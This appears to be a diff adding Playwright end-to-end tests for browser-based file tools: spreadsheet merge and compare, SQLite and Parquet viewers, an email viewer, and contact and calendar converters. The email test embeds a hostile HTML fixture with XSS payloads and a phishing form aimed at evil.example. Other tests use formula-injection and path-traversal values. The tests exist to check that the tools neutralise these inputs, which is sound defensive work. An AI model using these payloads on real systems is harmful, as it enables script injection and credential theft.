@@ -1,0 +1,555 @@
+import { randomBytes } from 'node:crypto';
+import { copyFileSync, mkdtempSync, readFileSync, rmSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { DatabaseSync } from 'node:sqlite';
+import type { Page } from '@playwright/test';
+import { msg, workbook } from '../../../packages/tools/test/make-files';
+import { downloaded, expect, readZip, test } from './fixtures';
+import { expectAccessible, pdfText } from './formats';
+
+const button = (page: Page, name: string) => page.getByRole('button', { name, exact: true });
+const tab = (page: Page, name: string | RegExp) =>
+	page.getByRole('radio', { name, exact: typeof name === 'string' });
+const picker = (page: Page) => page.locator('main input[type=file]').first();
+const upload = (name: string, content: string | Buffer, mimeType = 'application/octet-stream') => ({
+	name,
+	mimeType,
+	buffer: Buffer.from(content)
+});
+const csv = (name: string, text: string) => upload(name, text, 'text/csv');
+const fixture = (name: string) =>
+	readFileSync(new URL(`../../../packages/tools/test/fixtures/parquet/${name}`, import.meta.url));
+
+/** Presses a save button and gives the file it makes. */
+async function save(page: Page, name: string): Promise<[string, Buffer]> {
+	const [download] = await Promise.all([page.waitForEvent('download'), button(page, name).click()]);
+	return [download.suggestedFilename(), await downloaded(download)];
+}
+
+/** A saved sheet's cells, from its XML: a second opinion on what was written. */
+function cells(xlsx: Buffer, sheet = 1): Record<string, string> {
+	const xml = readZip(xlsx)[`xl/worksheets/sheet${sheet}.xml`]!.toString();
+	const found = xml.matchAll(/<c r="([A-Z]+\d+)"[^>]*><v>([^<]*)</g);
+	return Object.fromEntries([...found].map(([, at, value]) => [at!, value!] as const));
+}
+
+/** Readable by everyone, no wider than the screen, and nothing kept about the files. */
+async function settled(page: Page) {
+	await expectAccessible(page);
+	expect(await page.evaluate(() => document.documentElement.scrollWidth <= innerWidth)).toBe(true);
+	expect(page.url()).not.toMatch(/[?#]/);
+	const { origins } = await page.context().storageState({ indexedDB: true });
+	expect(JSON.stringify(origins)).not.toMatch(
+		/PrivateName|private-file|\.(?:xlsx|csv|db|parquet|eml|msg|vcf|ics)\b/
+	);
+}
+
+test.beforeEach(async ({ page, isMobile }) => {
+	if (isMobile) await page.setViewportSize({ width: 320, height: 700 });
+	await page.addInitScript(() => {
+		localStorage.setItem('tiffin:prefs', JSON.stringify({ keepShelf: true, calm: true }));
+	});
+});
+
+test('merges Excel and CSV files by column name and keeps every digit @smoke', async ({ page }) => {
+	await page.goto('tools/merge-spreadsheets');
+	await picker(page).setInputFiles([
+		upload(
+			'march.xlsx',
+			workbook({
+				Orders: [
+					['Order ID', 'City', 'Paid on', 'Amount'],
+					['00042', 'Pune', new Date(Date.UTC(2026, 2, 4)), 1250.5]
+				],
+				Notes: [['Not a table'], ['Leave me out']]
+			})
+		),
+		csv(
+			'april.csv',
+			'amount,order_id,Town,Phone\n99.90,1234567890123456789,नागपुर,+91 98765 43210\n'
+		)
+	]);
+	await expect(
+		page.getByRole('heading', { name: '4 columns aren’t in every table' })
+	).toBeVisible();
+	await expect(page.getByRole('checkbox', { name: /^Orders/ })).toBeChecked();
+	await expect(page.getByRole('checkbox', { name: /^Notes/ })).not.toBeChecked();
+
+	const preview = page.getByRole('region', { name: 'Preview of the merged table' });
+	await page.getByRole('combobox', { name: /^Town/ }).selectOption({ label: 'Put in “City”' });
+	await expect(preview.getByRole('columnheader', { name: 'Town' })).toHaveCount(0);
+	await page.getByRole('combobox', { name: /^Phone/ }).selectOption({ label: 'Leave out' });
+	await expect(page.getByRole('heading', { name: '2 rows, 5 columns' })).toBeVisible();
+	await expect(preview.getByRole('row').nth(2)).toContainText('1234567890123456789');
+	await expect(preview.getByRole('row').nth(2)).toContainText('नागपुर');
+	await settled(page);
+
+	const [name, xlsx] = await save(page, 'Save merged table');
+	expect(name).toBe('merged.xlsx');
+	expect(cells(xlsx)).toMatchObject({
+		A1: 'Source',
+		B1: 'Order ID',
+		A2: 'march.xlsx',
+		B2: '00042',
+		E2: '1250.5',
+		A3: 'april.csv',
+		B3: '1234567890123456789',
+		C3: 'नागपुर'
+	});
+	await tab(page, 'CSV').click();
+	const [, text] = await save(page, 'Save merged table');
+	expect(text.toString()).toBe(
+		'Source,Order ID,City,Paid on,Amount\r\nmarch.xlsx,00042,Pune,2026-03-04,1250.5\r\napril.csv,1234567890123456789,नागपुर,,99.90\r\n'
+	);
+	await tab(page, 'A sheet for each').click();
+	const [, together] = await save(page, 'Save workbook');
+	expect(cells(together, 2)).toMatchObject({ A1: 'amount', B2: '1234567890123456789' });
+
+	await picker(page).setInputFiles(upload('broken.xlsx', 'PK\u0003\u0004 not a workbook'));
+	await expect(page.getByRole('alert')).toContainText('Couldn’t read “broken.xlsx”');
+	await button(page, 'Start again').click();
+	await expect(page.getByRole('heading', { name: 'Merged result' })).toHaveCount(0);
+});
+
+test('compares two tables by an ID and lists repeated keys instead of guessing @smoke', async ({
+	page
+}) => {
+	await page.goto('tools/compare-spreadsheets');
+	await picker(page).setInputFiles([
+		csv(
+			'before.csv',
+			'Roll,Name,Marks\n007,Asha,81\n008,Imran,64\n009,Meena,90\n010,Asha,55\n010,Ravi,58\n'
+		),
+		csv(
+			'after.csv',
+			'Name,Roll,Marks,House\nMeena,009,90.0,Red\nAsha,007,84,Blue\nFarah,011,77,Red\nRavi,010,55,Blue\n'
+		)
+	]);
+	await expect(page.getByRole('checkbox', { name: 'Roll' })).toBeChecked();
+	const change = page.getByRole('listitem').filter({ hasText: 'Row 2, now 3' });
+	await expect(change.getByRole('heading')).toContainText('007');
+	await expect(change.locator('del')).toContainText('81');
+	await expect(change.locator('ins')).toContainText('84');
+	await expect(page.getByText('only one table has them: House')).toBeVisible();
+	await settled(page);
+
+	await tab(page, 'Added (1)').click();
+	await expect(page.getByRole('region', { name: 'Added rows' })).toContainText('Farah');
+	await tab(page, 'Repeated keys (1)').click();
+	await expect(page.getByRole('region', { name: 'Repeated keys' })).toContainText('5, 6');
+	const [, xlsx] = await save(page, 'Save Excel report');
+	expect(Object.values(cells(xlsx, 2))).toEqual(
+		expect.arrayContaining(['007', 'Marks', '81', '84'])
+	);
+	const [name, report] = await save(page, 'Save CSV report');
+	expect(name).toBe('after-changes.csv');
+	expect(report.toString()).toContain('Removed,3,,008,Name,Imran,');
+
+	// By position every row differs, because the order does.
+	await tab(page, 'Position').click();
+	await expect(tab(page, 'Changed (4)')).toBeVisible();
+	await button(page, 'Swap').click();
+	await expect(page.getByRole('heading', { name: 'Tables to compare' })).toBeVisible();
+	await expect(tab(page, 'Added (1)')).toBeVisible();
+});
+
+test('splits a table by a column into safely named files @smoke', async ({ page }) => {
+	await page.goto('tools/split-spreadsheet');
+	await picker(page).setInputFiles(
+		csv('visits.csv', 'City,Code,Note\nPune,007,=1+1\npune ,008,\n../../etc,009,x\n,010,blank\n')
+	);
+	await expect(page.getByRole('heading', { name: '3 files' })).toBeVisible();
+	await settled(page);
+	const [name, zip] = await save(page, 'Save all as ZIP');
+	expect(name).toBe('visits.zip');
+	const parts = readZip(zip);
+	expect(Object.keys(parts)).toEqual([
+		'visits-Pune.csv',
+		'visits-.._.._etc.csv',
+		'visits-blank.csv'
+	]);
+	expect(parts['visits-Pune.csv']!.toString()).toBe(
+		"City,Code,Note\r\nPune,007,'=1+1\r\npune ,008,\r\n"
+	);
+
+	await tab(page, 'Number of rows').click();
+	await page.getByRole('spinbutton', { name: 'Rows in each file' }).fill('3');
+	await expect(page.getByRole('heading', { name: '2 files' })).toBeVisible();
+	await tab(page, 'Excel (.xlsx)').click();
+	const [part, xlsx] = await save(page, 'Save visits-4-4.xlsx');
+	expect(part).toBe('visits-4-4.xlsx');
+	expect(cells(xlsx)).toMatchObject({ A1: 'City', B2: '010' });
+	await page.getByRole('spinbutton', { name: 'Rows in each file' }).fill('0');
+	await expect(page.getByRole('alert')).toContainText('whole number of rows');
+});
+
+test('browses a SQLite database with its latest changes, and never writes to it @smoke', async ({
+	page
+}) => {
+	const dir = mkdtempSync(join(tmpdir(), 'tiffin-e2e-'));
+	const path = join(dir, 'app.db');
+	const db = new DatabaseSync(path);
+	db.exec(`PRAGMA journal_mode = WAL;
+		CREATE TABLE people (id INTEGER PRIMARY KEY, name TEXT NOT NULL, pin TEXT, photo BLOB);
+		CREATE INDEX by_name ON people (name);
+		CREATE VIEW short AS SELECT name FROM people;
+		INSERT INTO people (name, pin, photo) VALUES ('अनीता', '0042', x'00ff10'), ('Ravi', '=1+1', NULL);
+		PRAGMA wal_checkpoint(TRUNCATE);
+		INSERT INTO people (name, pin) VALUES ('Added later', '');`);
+	for (const end of ['', '-wal']) copyFileSync(path + end, `${path}.copy${end}`);
+	db.close();
+	const [main, log] = ['', '-wal'].map((end) => readFileSync(`${path}.copy${end}`));
+	rmSync(dir, { recursive: true, force: true });
+
+	await page.goto('tools/sqlite-viewer');
+	await picker(page).setInputFiles(upload('secret.db', randomBytes(8192)));
+	await expect(page.getByRole('alert')).toContainText('looks encrypted');
+	await picker(page).setInputFiles(upload('app.db', main!));
+	const rows = page.getByRole('region', { name: 'Rows of people' });
+	await expect(page.getByText('Rows 1 to 2 of 2')).toBeVisible();
+	await expect(page.getByText('second file, app.db-wal')).toBeVisible();
+	await page.locator('main input[type=file]').nth(1).setInputFiles(upload('app.db-wal', log!));
+	await expect(page.getByText('Rows 1 to 3 of 3')).toBeVisible();
+	await expect(page.getByText(/^Includes \d+ changed pages from the -wal file/)).toBeVisible();
+	await expect(rows.getByRole('row').nth(1)).toContainText('3 B of binary data');
+	await settled(page);
+
+	await page.getByRole('searchbox', { name: 'Search every column' }).fill('नीत');
+	await expect(page.getByText('Rows 1 to 1 of 1')).toBeVisible();
+	const [name, text] = await save(page, 'Save as CSV');
+	expect(name).toBe('app-people.csv');
+	expect(text.toString()).toBe('id,name,pin,photo\r\n1,अनीता,0042,AP8Q\r\n');
+	await tab(page, 'Structure').click();
+	await expect(page.getByText('CREATE INDEX by_name ON people (name)')).toBeVisible();
+
+	await tab(page, 'Query').click();
+	const query = page.getByRole('textbox', { name: 'A SELECT query' });
+	await query.fill('DELETE FROM people');
+	await query.press('ControlOrMeta+Enter');
+	await expect(page.getByRole('alert')).toContainText('Only queries that read');
+	await query.fill('SELECT name, pin FROM people ORDER BY id DESC');
+	await query.press('ControlOrMeta+Enter');
+	await expect(page.getByRole('region', { name: 'Query result' })).toContainText('Added later');
+	const [, json] = await save(page, 'Save as JSON');
+	expect(JSON.parse(json.toString())).toEqual([
+		{ name: 'Added later', pin: '' },
+		{ name: 'Ravi', pin: '=1+1' },
+		{ name: 'अनीता', pin: '0042' }
+	]);
+});
+
+test('reads Parquet rows from later row groups and saves only the chosen columns @smoke', async ({
+	page
+}) => {
+	await page.goto('tools/parquet-viewer');
+	await picker(page).setInputFiles(upload('duckdb.parquet', fixture('duckdb.parquet')));
+	await expect(page.getByText('Rows 1 to 100 of 2,100')).toBeVisible();
+	await page.getByRole('spinbutton', { name: 'Go to row' }).fill('2090');
+	await button(page, 'Go').click();
+	await expect(page.getByText('Rows 2,090 to 2,100 of 2,100')).toBeVisible();
+	const rows = page.getByRole('region', { name: 'Rows of duckdb.parquet' });
+	await expect(rows.getByRole('row').nth(1)).toContainText('row 2089');
+	await settled(page);
+	await tab(page, 'Storage').click();
+	await expect(page.getByRole('region', { name: 'Stored columns' })).toContainText('ZSTD');
+	await button(page, 'None').click();
+	await expect(button(page, 'Save as CSV')).toBeDisabled();
+	await page.getByRole('checkbox', { name: 'label', exact: true }).check();
+	await page.getByRole('checkbox', { name: 'pair', exact: true }).check();
+	const [name, json] = await save(page, 'Save as JSON');
+	expect(name).toBe('duckdb.json');
+	const saved = JSON.parse(json.toString()) as unknown[];
+	expect(saved).toHaveLength(2100);
+	expect(saved[2099]).toEqual({ label: 'row 2099', pair: [2099, 2100] });
+
+	await picker(page).setInputFiles(upload('types.parquet', fixture('types.parquet')));
+	const types = page.getByRole('region', { name: 'Rows of types.parquet' });
+	for (const exact of ['9007199254740993', '18446744073709551615', 'अनीता'])
+		await expect(types).toContainText(exact);
+	await tab(page, 'Schema').click();
+	await settled(page);
+	await picker(page).setInputFiles(
+		upload('cut.parquet', fixture('duckdb.parquet').subarray(0, 9000))
+	);
+	await expect(page.getByRole('alert')).toBeVisible();
+});
+
+/** Everything a sender could try. The guard fixture fails the test on any request or policy violation. */
+const HOSTILE = `<html><head><base href="https://evil.example/"><meta http-equiv="refresh" content="0;url=https://evil.example/">
+<style>body{background:url(https://evil.example/css.png)}</style><link rel="stylesheet" href="https://evil.example/x.css"></head>
+<body onload="window.pwned=1" background="https://evil.example/bg.png">
+<script>window.pwned=1</script><img src="x" onerror="window.pwned=1"><img src="https://evil.example/pixel.gif" alt="Company logo">
+<svg onload="window.pwned=1"><a xlink:href="javascript:window.pwned=1"><text>drawing</text></a></svg>
+<form action="https://evil.example/login" style="display:block"><input name="getAttribute"><input name="replaceChildren"><input type="password"><button>Sign in</button></form>
+<iframe srcdoc="<script>parent.pwned=1</script>"></iframe><object data="https://evil.example/o"></object><video src="https://evil.example/v.mp4" autoplay></video>
+<p><a href="javascript:window.pwned=1">Run me</a> <a href="//evil.example/x">Relative</a> <a href="https://login.evil.example/">https://bank.example/login</a> <a href="https://www.bank.example/help">bank.example</a> <a href="https://evilbank.example/">bank.example</a></p>
+<p style="display:none">Hidden preview</p><p id="app" class="card primary" style="position:fixed;inset:0">Visible words</p>
+<p><img src="cid:logo" alt="Inside picture"></p>
+<math><mtext><table><mglyph><style><img src="x" onerror="window.pwned=1"></style></mglyph></table></mtext></math>
+</body></html>`;
+
+const eml = (html: string, attachments: string[][] = []) =>
+	[
+		'From: PrivateName <a@bank.example>',
+		'Reply-To: b@evil.example',
+		'To: you@example.com',
+		'Subject: Your account',
+		'Date: Thu, 12 Mar 2026 18:20:00 +0530',
+		'MIME-Version: 1.0',
+		'Content-Type: multipart/mixed; boundary="m"',
+		'',
+		'--m',
+		'Content-Type: text/html; charset=utf-8',
+		'Content-Transfer-Encoding: base64',
+		'',
+		Buffer.from(html).toString('base64'),
+		'--m',
+		'Content-Type: image/svg+xml; name="logo.svg"',
+		'Content-ID: <logo>',
+		'Content-Transfer-Encoding: base64',
+		'',
+		Buffer.from(
+			'<svg xmlns="http://www.w3.org/2000/svg" width="8" height="8" onload="parent.pwned=1"><script>parent.pwned=1</script><rect width="8" height="8"/></svg>'
+		).toString('base64'),
+		...attachments.flat(),
+		'--m--',
+		''
+	].join('\r\n');
+
+test('shows a hostile email without running, sending or fetching anything @smoke', async ({
+	page
+}) => {
+	await page.goto('tools/email-file-viewer');
+	const nested = [
+		'--m',
+		'Content-Type: message/rfc822',
+		'Content-Disposition: attachment; filename="forwarded.eml"',
+		'',
+		'From: c@example.com',
+		'Subject: Inside',
+		'',
+		'Second message'
+	];
+	const program = [
+		'--m',
+		'Content-Type: application/octet-stream',
+		'Content-Disposition: attachment; filename="invoice.pdf.js"',
+		'',
+		'alert(1)'
+	];
+	await picker(page).setInputFiles(
+		upload('private-file.eml', eml(HOSTILE, [program, nested]), 'message/rfc822')
+	);
+	await expect(page.getByRole('heading', { name: 'Your account' })).toBeVisible();
+	const message = page.getByRole('region', { name: 'Message' });
+	await expect(message).toContainText('Visible words');
+	await expect(message).not.toContainText('Hidden preview');
+	await expect(message.getByRole('img', { name: 'Inside picture' })).toBeVisible();
+	await expect(message).toContainText('[Company logo]');
+	await expect(page.getByText('One remote picture is blocked')).toBeVisible();
+	await expect(page.getByText('Replies go to a different address: b@evil.example')).toBeVisible();
+	const body = await message.locator('.mail').evaluate((mail) => ({
+		tags: [...new Set([...mail.querySelectorAll('*')].map((node) => node.localName))].sort(),
+		attributes: [
+			...new Set([...mail.querySelectorAll('*')].flatMap((node) => node.getAttributeNames()))
+		].sort(),
+		links: [...mail.querySelectorAll('a')].map((link) => link.getAttribute('href')),
+		position: getComputedStyle(mail.querySelector('p')!).position
+	}));
+	expect(
+		body.tags.filter((tag) => !/^(?:a|b|i|img|p|strong|table|tbody|tr|td)$/.test(tag))
+	).toEqual([]);
+	expect(body.attributes).toEqual(['alt', 'href', 'rel', 'src', 'target', 'title']);
+	expect(body.links).toEqual([
+		null,
+		null,
+		'https://login.evil.example/',
+		'https://www.bank.example/help',
+		'https://evilbank.example/'
+	]);
+	expect(body.position).toBe('static');
+	await expect(message.getByText('(goes to login.evil.example)')).toBeVisible();
+	await expect(message.getByText('(goes to evilbank.example)')).toBeVisible();
+	await expect(message.getByText(/goes to bank\.example/)).toHaveCount(0);
+	await settled(page);
+
+	const files = page.getByRole('list', { name: '2 attachments' });
+	await expect(files.getByRole('listitem').filter({ hasText: 'invoice.pdf.js' })).toContainText(
+		'Can run code'
+	);
+	const [name, pdf] = await save(page, 'PDF');
+	expect(name).toBe('Your account.pdf');
+	expect(pdfText(pdf)).toMatch(/Visible words/);
+	expect(pdfText(pdf)).not.toMatch(/Hidden preview/);
+	const [, text] = await save(page, 'Text');
+	expect(text.toString()).toContain('https://bank.example/login (https://login.evil.example/)');
+	const [, zip] = await save(page, 'All attachments (ZIP)');
+	expect(Object.keys(readZip(zip))).toEqual(['invoice.pdf.js', 'forwarded.eml']);
+
+	await button(page, 'Open forwarded.eml').click();
+	await expect(page.getByRole('heading', { name: 'Inside' })).toBeVisible();
+	await expect(message).toHaveText('Second message');
+	await button(page, 'Back to “Your account”').click();
+	await expect(message).toContainText('Visible words');
+	expect(await page.evaluate(() => (window as { pwned?: number }).pwned)).toBeUndefined();
+	await button(page, 'Close').click();
+	await expect(page.getByText('Your account')).toHaveCount(0);
+});
+
+test('opens an Outlook message and saves it as .eml', async ({ page }) => {
+	await page.goto('tools/email-file-viewer');
+	const outlook = msg(
+		{
+			'0037001F': 'बिल for March',
+			'1000001F': 'Plain body',
+			'0C1A001F': 'Asha',
+			'0C1F001F': 'asha@example.com',
+			'0C1E001F': 'SMTP'
+		},
+		{
+			attachments: [
+				{ '3707001F': 'notes.txt', '37010102': new Uint8Array(Buffer.from('Hi')), '37050003': 1 }
+			]
+		}
+	);
+	await picker(page).setInputFiles(upload('mail.msg', Buffer.from(outlook)));
+	await expect(page.getByRole('heading', { name: 'बिल for March' })).toBeVisible();
+	await expect(page.getByRole('region', { name: 'Message' })).toHaveText('Plain body');
+	const [name, note] = await save(page, 'Save notes.txt');
+	expect([name, note.toString()]).toEqual(['notes.txt', 'Hi']);
+	const [, copy] = await save(page, 'Email (.eml)');
+	expect(copy.toString()).toContain('asha@example.com');
+	await picker(page).setInputFiles(upload('photo.eml', randomBytes(600)));
+	await expect(page.getByRole('alert')).toBeVisible();
+});
+
+const VCF = [
+	'BEGIN:VCARD\r\nVERSION:2.1\r\nN;CHARSET=UTF-8;ENCODING=QUOTED-PRINTABLE:=E0=A4=B6=E0=A4=B0=E0=A5=8D=E0=A4=AE=E0=A4=BE;=E0=A4=B0=E0=A4=B5=E0=A4=BF\r\nTEL;CELL:09876501234\r\nEND:VCARD\r\n',
+	'BEGIN:VCARD\r\nVERSION:3.0\r\nN:Rao;PrivateName;;;\r\nFN:PrivateName Rao\r\nTEL;TYPE=CELL:+91 98765 43210\r\nORG:Clinic\r\nEND:VCARD\r\n',
+	'BEGIN:VCARD\r\nVERSION:4.0\r\nFN:P. Rao\r\nTEL;VALUE=uri:tel:+91-98765-43210\r\nORG:Hospital\r\nEND:VCARD\r\n'
+];
+
+test('turns contacts into a table and back, and merges duplicates only when told @smoke', async ({
+	page
+}) => {
+	await page.goto('tools/contacts-converter');
+	await picker(page).setInputFiles(
+		VCF.map((card, i) => upload(`private-file-${i}.vcf`, card, 'text/vcard'))
+	);
+	await expect(page.getByRole('heading', { name: '3 contacts' })).toBeVisible();
+	const list = page.getByRole('region', { name: 'Contacts', exact: true });
+	await expect(list).toContainText('रवि शर्मा');
+	await expect(list).toContainText('09876501234');
+	const group = page.getByRole('group', { name: 'Same number' });
+	await expect(group.getByRole('checkbox')).toHaveCount(2);
+	await settled(page);
+
+	await group.getByRole('button', { name: 'Merge' }).click();
+	await expect(page.getByRole('heading', { name: '2 contacts' })).toBeVisible();
+	await expect(page.getByText('No duplicates left to check')).toBeVisible();
+	await button(page, 'Undo the last merge').click();
+	await expect(page.getByRole('heading', { name: '3 contacts' })).toBeVisible();
+	await group.getByRole('button', { name: 'Keep apart' }).click();
+	await expect(group).toHaveCount(0);
+
+	const [name, xlsx] = await save(page, 'Save contacts');
+	expect(name).toBe('contacts.xlsx');
+	expect(Object.values(cells(xlsx))).toEqual(
+		expect.arrayContaining(['रवि शर्मा', '09876501234', '+91 98765 43210', 'Hospital'])
+	);
+	await tab(page, 'CSV').click();
+	await page.getByRole('combobox', { name: 'Columns' }).selectOption('google');
+	const [, google] = await save(page, 'Save contacts');
+	expect(google.toString()).toContain('+91 98765 43210');
+
+	const table = 'Student,Mobile No,Blood group\nआशा पाटील,+919876500001,O+\nRavi,9.19877E+11,B-\n';
+	await picker(page).setInputFiles(csv('class.csv', table));
+	await expect(page.getByRole('heading', { name: '2 contacts' })).toBeVisible();
+	await expect(page.getByText('rounded the phone number in row 3')).toBeVisible();
+	await page.getByRole('combobox', { name: /^Student/ }).selectOption({ label: 'Full name' });
+	await expect(list).toContainText('आशा पाटील');
+	await settled(page);
+	const [card, vcard] = await save(page, 'Save contacts');
+	expect(card).toBe('class.vcf');
+	expect(vcard.toString()).toMatch(
+		/VERSION:3\.0\r\n[\s\S]*FN:आशा पाटील\r\n[\s\S]*TEL[^\r]*:\+919876500001/
+	);
+});
+
+test('makes calendar events that keep their time when the clocks change @smoke', async ({
+	page
+}) => {
+	await page.goto('tools/calendar-file-maker');
+	await page.getByRole('textbox', { name: 'Title' }).fill('Team call, weekly');
+	await page.getByLabel('Starts').fill('2026-03-02');
+	await page.getByRole('combobox', { name: 'Time zone where it happens' }).fill('America/New_York');
+	await page.getByRole('combobox', { name: 'Repeats' }).selectOption('week');
+	const dates = page.getByRole('region', { name: 'When it happens' });
+	await expect(dates.getByRole('listitem').nth(1)).toContainText('Mon, Mar 9, 2026');
+	await button(page, 'Add a reminder').click();
+	await settled(page);
+	await button(page, 'Add to the list').click();
+	await expect(page.getByText('“Team call, weekly” is in the list.')).toBeVisible();
+	const [name, ics] = await save(page, 'Save .ics file');
+	expect(name).toBe('events.ics');
+	const text = ics.toString();
+	for (const line of [
+		'SUMMARY:Team call\\, weekly',
+		'DTSTART;TZID=America/New_York:20260302T090000',
+		'DTEND;TZID=America/New_York:20260302T100000',
+		'RRULE:FREQ=WEEKLY;BYDAY=MO',
+		'RRULE:FREQ=YEARLY;BYMONTH=3;BYDAY=2SU',
+		'TRIGGER:-PT15M'
+	])
+		expect(text.split('\r\n')).toContain(line);
+
+	await button(page, 'Change Team call, weekly').click();
+	await page.getByRole('textbox', { name: 'Title' }).fill('');
+	await button(page, 'Save changes').click();
+	await expect(page.getByRole('alert')).toHaveText('Give the event a title.');
+	await button(page, 'Cancel').click();
+
+	await tab(page, 'Check a file').click();
+	await picker(page).setInputFiles(upload('events.ics', ics, 'text/calendar'));
+	await expect(page.getByText('Nothing wrong was found.')).toBeVisible();
+	await button(page, 'Choose files').click();
+	const old = text.replace(/BYMONTH=3;BYDAY=2SU/, 'BYMONTH=4;BYDAY=1SU');
+	await picker(page).setInputFiles(upload('old.ics', old, 'text/calendar'));
+	await expect(page.getByText(/put America\/New_York at UTC-05:00 on 2026-03-09/)).toBeVisible();
+	await settled(page);
+});
+
+test('reads events from a table and asks which way round its dates are', async ({ page }) => {
+	await page.goto('tools/calendar-file-maker');
+	await tab(page, 'From a table').click();
+	await picker(page).setInputFiles(
+		csv('plan.csv', 'Event,Date,Time,Room\nCall,03/04/2026,9:00,A1\nExam,05/04/2026,25:00,B2\n')
+	);
+	await expect(page.getByText('Which comes first?')).toBeVisible();
+	await expect(page.getByText('Row 3: The time “25:00” can’t be read.')).toBeVisible();
+	await tab(page, 'Month: 4 March').click();
+	await expect(button(page, 'Add one event to the list')).toBeEnabled();
+	await settled(page);
+	await button(page, 'Add one event to the list').click();
+	const [, ics] = await save(page, 'Save .ics file');
+	expect(ics.toString()).toMatch(/DTSTART;TZID=[^:]+:20260304T090000/);
+	expect(ics.toString()).toContain('LOCATION:A1');
+});
+
+test('each file tool explains itself with an example of its own', async ({ page }) => {
+	for (const [slug, shown] of [
+		['merge-spreadsheets', 'Merged result'],
+		['compare-spreadsheets', 'What changed'],
+		['split-spreadsheet', '3 files'],
+		['sqlite-viewer', 'customers'],
+		['parquet-viewer', 'example-trips.parquet'],
+		['email-file-viewer', 'Picnic on Saturday 🧺'],
+		['contacts-converter', '3 contacts']
+	] as const) {
+		await page.goto(`tools/${slug}`);
+		await button(page, 'Try an example').click();
+		await expect(page.getByRole('heading', { name: shown })).toBeVisible();
+		await expect(page.getByRole('alert')).toHaveCount(0);
+	}
+});
